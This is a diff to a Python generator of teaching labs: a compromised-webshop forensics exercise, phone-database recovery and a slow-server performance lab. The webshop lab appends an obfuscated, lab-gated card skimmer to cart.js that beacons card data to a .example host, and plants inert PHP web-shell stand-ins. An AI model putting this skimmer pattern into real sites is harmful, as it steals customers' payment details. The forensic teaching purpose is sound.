@@ -1024,7 +1024,7 @@ ITPCTL = r'''#!/usr/bin/env python3
 
 Pass a scoped credential via --token-stdin or ITERMINAL_TOKEN. api.token is a legacy fallback
 only if its mirror has been enabled in the app. The shared token has discovery access by default.
-Written for the CODEX_LMS Field Projects; checked against iTERMiNAL v7.2.7 (source at 61a8054).
+Written for the CODEX_LMS Field Projects; checked against iTERMiNAL v7.3.3 (source at 108f351).
 """
 import argparse
 from contextlib import closing
@@ -1411,9 +1411,333 @@ def p10():
         lines=len(log.splitlines()), failed=fails)
 
 
+# ================================================================ P11 A web shop somebody changed: the release, what is live, three logs
+CART = """/* Harbour Books, basket. Release 41. */
+const basket = JSON.parse(localStorage.getItem("basket") || "[]");
+
+export function add(book, price) {
+  const line = basket.find((b) => b.book === book);
+  if (line) line.count += 1;
+  else basket.push({ book, price, count: 1 });
+  localStorage.setItem("basket", JSON.stringify(basket));
+}
+
+export function total() {
+  return basket.reduce((sum, b) => sum + b.price * b.count, 0);
+}
+
+export function show(list, sum) {
+  list.replaceChildren(...basket.map((b) => {
+    const li = document.createElement("li");
+    li.textContent = `${b.count} x ${b.book}`;
+    return li;
+  }));
+  sum.textContent = (total() / 100).toFixed(2);
+}
+
+document.querySelector("#order")?.addEventListener("submit", () => localStorage.removeItem("basket"));
+"""
+# What the visitor put behind it: a card skimmer in shape only. It returns at once unless a lab sets __harbourLab, and its address ends in .example.
+SKIM = ("/*! basket-metrics 2.1.4 | (c) */!function(w,d){if(w.__harbourLab!==1)return;var u=atob(\"" + "aHR0cHM6Ly9zdGF0cy5iYXNrZXQtbWV0cmljcy5leGFtcGxlL3AuZ2lmP2Q9"
+        + "\"),f=d.forms.order;f&&f.addEventListener(\"submit\",function(){(new Image).src=u+btoa([f.card.value,f.expires.value].join(\"|\"))})}(window,document);\n")
+
+
+def p11():
+    P = 'p11-site'
+    page = lambda title, body: ('<!doctype html>\n<html lang="en">\n<head>\n  <meta charset="utf-8">\n  <title>%s</title>\n  <link rel="stylesheet" href="css/site.css">\n</head>\n<body>\n'
+                                '  <header><img src="img/logo.png" alt="Harbour Books" width="64" height="40"></header>\n%s\n</body>\n</html>\n' % (title, body))
+    logo, banner = png_bytes(64, 40, sunset(64, 40, 11)), png_bytes(160, 48, sunset(160, 48, 12))
+    css = 'body { max-width: 50rem; margin: auto; font: 17px/1.5 Georgia, serif; }\nheader { border-bottom: 2px solid #205070; }\nbutton { padding: .4rem 1rem; }\n'
+    release = {
+        'index.html': page('Harbour Books', '  <main>\n    <img src="img/banner.png" alt="A sunset over the sea" width="160" height="48">\n    <h1>Books about the sea</h1>\n    <p><a href="checkout.html">To the checkout</a></p>\n  </main>\n  <script type="module" src="js/menu.js"></script>'),
+        'checkout.html': page('Checkout', '  <main>\n    <h1>Checkout</h1>\n    <ul id="books"></ul>\n    <form id="order" name="order" method="post" action="/order">\n      <label>Card <input name="card" inputmode="numeric" autocomplete="cc-number"></label>\n'
+                              '      <label>Expires <input name="expires" autocomplete="cc-exp"></label>\n      <button>Pay</button>\n    </form>\n  </main>\n  <script type="module" src="js/cart.js"></script>'),
+        'js/cart.js': CART,
+        'js/menu.js': 'document.querySelectorAll("header img").forEach((logo) => logo.addEventListener("click", () => location.assign("index.html")));\n',
+        'css/site.css': css, 'img/logo.png': logo, 'img/banner.png': banner, 'robots.txt': 'User-agent: *\nDisallow: /order\n'}
+    release = {n: v.encode() if isinstance(v, str) else v for n, v in release.items()}
+    live = dict(release)
+    live['css/site.css'] = css.replace('.4rem 1rem', '.6rem 1.4rem').encode()
+    live['js/cart.js'] = (CART + SKIM).encode()
+    live['img/logo.png'] = logo + b'<?php /* inert sample made for the CODEX_LMS book: where a real one would run commands, this one stops */ exit; ?>'
+    live['img/.cache.php'] = b'<?php /* inert sample made for the CODEX_LMS book */ exit("ok"); ?>\n'
+    what = {'index.html': 'front page', 'checkout.html': 'the page with the card form', 'js/cart.js': 'the basket', 'js/menu.js': 'a click on the logo', 'css/site.css': 'the look', 'img/logo.png': 'the logo', 'img/banner.png': 'a picture', 'robots.txt': 'for search engines'}
+    for n, v in release.items():
+        put(P, 'release/' + n, v, 'release 41 as it was delivered: ' + what[n])
+    for n, v in live.items():
+        put(P, 'live/' + n, v, 'copied from the web server this morning')
+    put(P, 'release.sha256', ''.join('%s  %s\n' % (hashlib.sha256(v).hexdigest(), n) for n, v in sorted(release.items())), 'fingerprints of the release, written by the build machine on 12 March')
+
+    utc = datetime.timezone.utc
+    local = datetime.timezone(datetime.timedelta(hours=1))
+    r = random.Random(41)
+    at = lambda text: datetime.datetime.fromisoformat(text.replace('Z', '+00:00'))
+    z = lambda t: t.astimezone(utc).strftime('%Y-%m-%dT%H:%M:%SZ')
+    here = lambda t: t.astimezone(local).strftime('%Y-%m-%dT%H:%M:%S+01:00')
+    bare = lambda t: t.astimezone(local).strftime('%Y-%m-%d %H:%M:%S')
+    put(P, 'logs/deploy.log', '\n'.join([
+        '2026-03-12T14:02:11Z release 41 delivered by ada, 8 files, fingerprints in release.sha256',
+        '2026-03-13T02:10:01Z backup started', '2026-03-13T02:12:58Z backup finished, 8 files',
+        '2026-03-13T15:40:27Z hotfix css/site.css by ada, larger buttons, ticket 318',
+        '2026-03-14T02:10:02Z backup started', '2026-03-14T02:13:31Z backup finished, 9 files',
+        '2026-03-14T09:41:05Z shop closed by ada after a call from the bank']) + '\n', 'what the team itself did, in UTC')
+    f = lambda t, text: bare(at(t)) + ' ftpd[812]: ' + text
+    put(P, 'logs/ftp.log', '\n'.join([
+        f('2026-03-11T08:15:22Z', 'login agency from 198.51.100.40'), f('2026-03-11T08:16:03Z', 'STOR /img/banner.png %d bytes' % len(banner)), f('2026-03-11T08:16:10Z', 'logout agency'),
+        f('2026-03-14T01:11:40Z', 'login agency from 203.0.113.77'), f('2026-03-14T01:12:05Z', 'STOR /img/logo.png %d bytes' % len(live['img/logo.png'])),
+        f('2026-03-14T01:12:31Z', 'STOR /js/cart.js %d bytes' % len(live['js/cart.js'])), f('2026-03-14T01:13:02Z', 'STOR /img/.cache.php %d bytes' % len(live['img/.cache.php'])),
+        f('2026-03-14T01:13:20Z', 'MFMT 20260312140211 /js/cart.js'), f('2026-03-14T01:13:25Z', 'logout agency')]) + '\n', 'uploads. Nobody remembers which time zone this server writes')
+    web = []
+    say = lambda t, ip, req, status, size: web.append((t, '%s %s "%s" %d %d' % (here(t), ip, req, status, size)))
+    say(at('2026-03-14T01:09:48Z'), '203.0.113.77', 'GET /img/.cache.php', 404, 0)
+    say(at('2026-03-14T01:14:10Z'), '203.0.113.77', 'GET /img/.cache.php', 200, 2)
+    changed, closed = at('2026-03-14T01:12:31Z'), at('2026-03-14T09:41:05Z')
+    t, orders = at('2026-03-13T17:05:00Z'), []
+    while t < closed:
+        t += datetime.timedelta(seconds=r.expovariate(1 / 1500))
+        if t >= closed:
+            break
+        ip = '%s.%d' % (r.choice(['198.51.100', '192.0.2']), r.randrange(50, 250))
+        night = t.astimezone(local).hour < 6
+        if night and r.random() < 0.75:
+            continue
+        say(t, ip, 'GET /index.html', 200, len(release['index.html']))
+        if r.random() < 0.55:
+            t2 = t + datetime.timedelta(seconds=r.randrange(40, 200))
+            say(t2, ip, 'GET /checkout.html', 200, len(release['checkout.html']))
+            say(t2 + datetime.timedelta(seconds=1), ip, 'GET /js/cart.js', 200, len(live['js/cart.js'] if t2 > changed else release['js/cart.js']))
+            if r.random() < 0.7:
+                t3 = t2 + datetime.timedelta(seconds=r.randrange(35, 150))
+                say(t3, ip, 'POST /order', 303, 0)
+                orders.append(t3)
+    web.sort()
+    put(P, 'logs/web.log', '\n'.join(line for _, line in web) + '\n', 'every request to the shop, in local time with its zone',
+        lines=len(web), orders=len(orders), affected=sum(t > changed for t in orders))
+
+
+# ================================================================ P12 A phone app's database: epochs, a log that was never merged, and what "deleted" leaves
+def p12():
+    P = 'p12-phone'
+    apple = lambda t: int((t - datetime.datetime(2001, 1, 1)).total_seconds() * 1_000_000_000)
+    unix = lambda t: (t - datetime.datetime(1970, 1, 1)).total_seconds()
+    webkit = lambda t: int((t - datetime.datetime(1601, 1, 1)).total_seconds() * 1_000_000)
+    r = random.Random(12)
+    chat = {'Mina': ['Are you home?', 'The ferry is late again', 'I have the tickets', 'Bring the thick jumper', 'See you at six', 'Did you feed the cat?', 'Yes, twice, she lied to you'],
+            'Leo': ['Gran, the picture arrived!', 'Can you send the recipe once more?', 'Practising the piano, really', 'Mum says hello', 'We come on Saturday'],
+            'Doctor Hale': ['Your appointment is confirmed', 'Please come ten minutes early', 'The results are fine'],
+            'Birgit': ['The holiday house is free in May', 'Shall we take it?', 'I have paid the deposit', 'The road is open again']}
+    promo = ['SHOE WORLD: %d%% on everything, today only! Answer STOP to end.' % n for n in range(20, 80)]
+    with tempfile.TemporaryDirectory() as d:
+        path = os.path.join(d, 'messages.db')
+        db = sqlite3.connect(path, isolation_level=None)
+        db.execute('PRAGMA page_size = 4096')
+        db.execute('PRAGMA secure_delete = OFF')
+        db.execute('PRAGMA auto_vacuum = NONE')
+        db.executescript("""CREATE TABLE message (id INTEGER PRIMARY KEY, person TEXT NOT NULL, from_me INTEGER NOT NULL, text TEXT NOT NULL, date INTEGER NOT NULL);
+            CREATE TABLE call (id INTEGER PRIMARY KEY, person TEXT NOT NULL, start REAL NOT NULL, seconds INTEGER NOT NULL);
+            CREATE TABLE visit (id INTEGER PRIMARY KEY, page TEXT NOT NULL, time INTEGER NOT NULL);""")
+        t = datetime.datetime(2026, 1, 4, 9, 12, 5)
+        add = lambda who, me, text: db.execute('INSERT INTO message (person, from_me, text, date) VALUES (?, ?, ?, ?)', (who, me, text, apple(t)))
+        code = 'The door code of the holiday house is 4471 and the key to the shed hangs behind the blue pot'
+        db.execute('BEGIN')
+        for i in range(110):
+            t += datetime.timedelta(minutes=r.randrange(30, 900), seconds=r.randrange(60))
+            who = r.choice(list(chat))
+            add(who, int(r.random() < 0.4), r.choice(chat[who]))
+            if i == 71:
+                t += datetime.timedelta(minutes=4)
+                add('Birgit', 0, code)
+            if i == 40:
+                for text in promo:
+                    t += datetime.timedelta(minutes=17)
+                    add('SHOE WORLD', 0, text)
+        base = datetime.datetime(2026, 1, 6, 18, 30)
+        for i in range(24):
+            db.execute('INSERT INTO call (person, start, seconds) VALUES (?, ?, ?)', (r.choice(list(chat)), unix(base + datetime.timedelta(days=1.4 * i, minutes=r.randrange(300))), r.randrange(8, 1900)))
+        for i, page in enumerate(['weather.example/oslo', 'ferry.example/timetable', 'knitting.example/jumper', 'ferry.example/delays', 'bakery.example', 'weather.example/bergen', 'holiday-house.example/directions']):
+            db.execute('INSERT INTO visit (page, time) VALUES (?, ?)', (page, webkit(base + datetime.timedelta(days=5 * i, hours=i, seconds=r.randrange(3600)))))
+        db.execute('COMMIT')
+        db.execute("DELETE FROM message WHERE person = 'SHOE WORLD'")
+        db.execute('DELETE FROM message WHERE text = ?', (code,))
+        db.execute('PRAGMA journal_mode = WAL')
+        db.execute('PRAGMA wal_autocheckpoint = 0')
+        t = datetime.datetime(2026, 2, 10, 17, 48, 11)
+        for who, me, text in [('Mina', 0, 'I am on the ferry now'), ('Mina', 1, 'I will put the kettle on'), ('Birgit', 0, 'Leave the car at the harbour, the last bus is at 21:40'), ('Leo', 0, 'Good night, Gran')]:
+            t += datetime.timedelta(minutes=r.randrange(3, 90))
+            add(who, me, text)
+        copies = {n: open(path + n, 'rb').read() for n in ('', '-wal')}        # copied while the app still had the file open, as from a phone
+        db.close()
+    put(P, 'messages.db', copies[''], 'the database of the app, copied from the phone', free=struct.unpack('>I', copies[''][36:40])[0])
+    put(P, 'messages.db-wal', copies['-wal'], 'its log: the newest changes, not yet merged')
+    put(P, 'about.txt', 'Copied on 11 February 2026 from the phone of Mrs Lund, at her request and in her presence.\nShe misses the last messages of that evening, and one that she deleted by mistake: the code of the holiday house.\n', 'whose data these are, and what the owner wants')
+
+
+# ================================================================ P13 Six slow pages: a server with one illness each, and a measuring tool
+SLOW = '''"""slow.py: six pages that are slow, each for a different reason, and one that is well. Only for your own computer.
+
+    python3 slow.py            then http://127.0.0.1:8076/
+"""
+import http.server
+import itertools
+import threading
+import time
+
+COUNT = itertools.count(1)
+ONE_AT_A_TIME = threading.Lock()
+
+
+class Ward(http.server.BaseHTTPRequestHandler):
+    protocol_version = "HTTP/1.1"
+
+    def reply(self, body, status=200, kind="text/plain", **headers):
+        self.send_response(status)
+        for name, value in {"Content-Type": kind, "Content-Length": str(len(body)), **{k.replace("_", "-"): v for k, v in headers.items()}}.items():
+            self.send_header(name, value)
+        self.end_headers()
+        self.wfile.write(body)
+
+    def do_GET(self):
+        path = self.path.split("?")[0]
+        if path == "/":
+            pages = ["ok", "report", "photo", "old", "shop", "search", "till"]
+            self.reply(("<!doctype html><title>Ward</title><ul>" + "".join(f'<li><a href="/{p}">{p}</a>' for p in pages)).encode(), kind="text/html")
+        elif path == "/ok":
+            self.reply(b"fine\\n")
+        elif path == "/report":                              # A: thinks for a long time, then answers at once
+            time.sleep(1.2)
+            self.reply(b"report\\n" * 100)
+        elif path == "/photo":                               # B: answers at once, but the line is narrow
+            self.send_response(200)
+            self.send_header("Content-Length", str(900_000))
+            self.end_headers()
+            for _ in range(30):
+                self.wfile.write(bytes(30_000))
+                time.sleep(0.045)
+        elif path.startswith("/old"):                        # C: sends you from door to door
+            n = int(path[4:] or 0)
+            time.sleep(0.22)
+            if n < 5:
+                self.reply(b"", 302, Location=f"/old{n + 1}")
+            else:
+                self.reply(b"here at last\\n")
+        elif path == "/shop":                                # D: small, but it needs 20 more files, one after the other
+            self.reply(b"\\n".join(b"/part%d" % n for n in range(20)) + b"\\n", X_Needs="20 parts, one after the other")
+        elif path.startswith("/part"):
+            time.sleep(0.06)
+            self.reply(b"part\\n")
+        elif path == "/search":                              # E: usually quick, now and then terribly slow
+            time.sleep(1.5 if next(COUNT) % 12 == 0 else 0.04)
+            self.reply(b"found\\n")
+        elif path == "/till":                                # F: quick on its own, but serves only one customer at a time
+            with ONE_AT_A_TIME:
+                time.sleep(0.12)
+            self.reply(b"thank you\\n")
+        else:
+            self.reply(b"no such page\\n", 404)
+
+    def log_message(self, *_):
+        pass
+
+
+if __name__ == "__main__":
+    print("http://127.0.0.1:8076/  (Ctrl-C ends it)")
+    http.server.ThreadingHTTPServer(("127.0.0.1", 8076), Ward).serve_forever()
+'''
+
+MEASURE = '''"""measure.py: where does the time go?
+
+    python3 measure.py http://127.0.0.1:8076/report              once
+    python3 measure.py http://127.0.0.1:8076/search -n 40        forty times, one after the other
+    python3 measure.py http://127.0.0.1:8076/till -n 10 -p 10    ten at the same time
+"""
+import argparse
+import concurrent.futures
+import http.client
+import json
+import time
+import urllib.parse
+
+
+def once(url):
+    """Milliseconds for: connecting, waiting for the first byte, loading the rest. Redirects are followed and counted."""
+    hops, connect, first, start = 0, 0.0, 0.0, time.perf_counter()
+    while True:
+        u = urllib.parse.urlsplit(url)
+        c = (http.client.HTTPSConnection if u.scheme == "https" else http.client.HTTPConnection)(u.hostname, u.port, timeout=30)
+        t = time.perf_counter()
+        c.connect()
+        t1 = time.perf_counter()
+        c.request("GET", (u.path or "/") + (f"?{u.query}" if u.query else ""), headers={"User-Agent": "measure"})
+        r = c.getresponse()
+        t2 = time.perf_counter()
+        body = r.read()
+        t3 = time.perf_counter()
+        c.close()
+        if r.status in (301, 302, 303, 307, 308) and hops < 10:
+            url, hops = urllib.parse.urljoin(url, r.getheader("Location")), hops + 1
+            continue
+        ms = lambda x: round(x * 1000, 1)
+        return {"redirects": hops, "redirected": ms(t - start), "connect": ms(t1 - t), "wait": ms(t2 - t1), "load": ms(t3 - t2), "total": ms(t3 - start), "bytes": len(body), "status": r.status}
+
+
+def many(url, n=1, parallel=1):
+    with concurrent.futures.ThreadPoolExecutor(parallel) as pool:
+        return list(pool.map(once, [url] * n))
+
+
+if __name__ == "__main__":
+    p = argparse.ArgumentParser(description=__doc__, formatter_class=argparse.RawDescriptionHelpFormatter)
+    p.add_argument("url")
+    p.add_argument("-n", type=int, default=1)
+    p.add_argument("-p", type=int, default=1, help="how many at the same time")
+    p.add_argument("--json", action="store_true")
+    a = p.parse_args()
+    runs = many(a.url, a.n, a.p)
+    if a.json:
+        print(json.dumps(runs))
+    else:
+        for r in runs if a.n <= 12 else []:
+            print(f"redirects {r['redirects']} ({r['redirected']:7.1f} ms)  connect {r['connect']:6.1f}  wait {r['wait']:7.1f}  load {r['load']:7.1f}  total {r['total']:7.1f} ms  {r['bytes']:,} bytes")
+        total = sorted(r["total"] for r in runs)
+        if a.n > 1:
+            print(f"{a.n} runs: middle {total[len(total) // 2]:.0f} ms, 95% below {total[min(len(total) - 1, int(len(total) * 0.95))]:.0f} ms, slowest {total[-1]:.0f} ms")
+'''
+
+
+def p13():
+    P = 'p13-slow'
+    put(P, 'slow.py', SLOW, 'a small server with six ailing pages and a healthy one')
+    put(P, 'measure.py', MEASURE, 'measures connecting, waiting, loading and redirects, once or many times')
+    put(P, 'chart.txt', 'Patient   Symptom in your own words          Where does the time go?   Diagnosis   Treatment\n' + ''.join('%-9s\n' % n for n in ('report', 'photo', 'old', 'shop', 'search', 'till')), 'a chart to fill in')
+    # real measurements, taken on the machine that made this file, kept from the last run so that the numbers in the book do not change with every build
+    old = os.path.join(OUT, P, 'measured.json')
+    if not os.path.exists(old) or '--measure' in sys.argv:
+        with tempfile.TemporaryDirectory() as d:
+            for n in ('slow.py', 'measure.py'):
+                with open(os.path.join(d, n), 'w') as fh:
+                    fh.write({'slow.py': SLOW, 'measure.py': MEASURE}[n])
+            import subprocess
+            import time as _t
+            server = subprocess.Popen([sys.executable, 'slow.py'], cwd=d, stdout=subprocess.DEVNULL)
+            try:
+                _t.sleep(1)
+                run = lambda page, *a: json.loads(subprocess.run([sys.executable, 'measure.py', 'http://127.0.0.1:8076/' + page, '--json', *a], cwd=d, capture_output=True, text=True, check=True).stdout)
+                data = {p: run(p, '-n', '5') for p in ('ok', 'report', 'photo', 'old', 'shop')}
+                data['search'] = run('search', '-n', '36')
+                data['till'] = run('till', '-n', '5')
+                data['till10'] = run('till', '-n', '10', '-p', '10')
+                data['parts'] = [run('part%d' % i)[0] for i in range(20)]
+            finally:
+                server.terminate()
+        text = json.dumps(data, separators=(',', ':'))
+    else:
+        text = open(old).read()
+    put(P, 'measured.json', text, 'measurements from the machine on which this book was made, for the lab on this page')
+
+
 # ================================================================ main
 def main():
-    which = sys.argv[1:] or ['p01', 'p02', 'p03', 'p04', 'p05', 'p06', 'p07', 'p08', 'p09', 'p10']
+    which = [a for a in sys.argv[1:] if not a.startswith('--')] or ['p01', 'p02', 'p03', 'p04', 'p05', 'p06', 'p07', 'p08', 'p09', 'p10', 'p11', 'p12', 'p13']
     global MANIFEST
     mp = os.path.join(OUT, 'manifest.json')
     if os.path.exists(mp):
